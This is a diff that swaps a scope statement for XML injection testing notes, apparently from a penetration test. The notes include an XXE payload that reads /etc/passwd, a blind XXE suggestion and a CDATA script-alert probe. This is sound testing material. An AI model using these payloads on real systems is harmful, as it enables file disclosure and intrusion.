@@ -1,1 +1,31 @@
-All AI-related components, features, integrations, machine learning models, LLMs, AI APIs, and AI-driven functionalities are explicitly out of scope for this security assessment.
+<test>abc</test>
+
+or
+
+<abc/>
+
+See if the parser accepts it or produces different errors.
+
+2. XXE (High severity if successful)
+<?xml version="1.0"?>
+<!DOCTYPE root [
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<root>&xxe;</root>
+
+Also try a blind XXE payload with Burp Collaborator.
+
+3. Special characters
+<
+>
+&
+"
+'
+]]>
+
+Check whether errors change.
+
+4. CDATA
+<![CDATA[<script>alert(1)</script>]]>
+5. Nested tags
+<a><b>test</b></a>
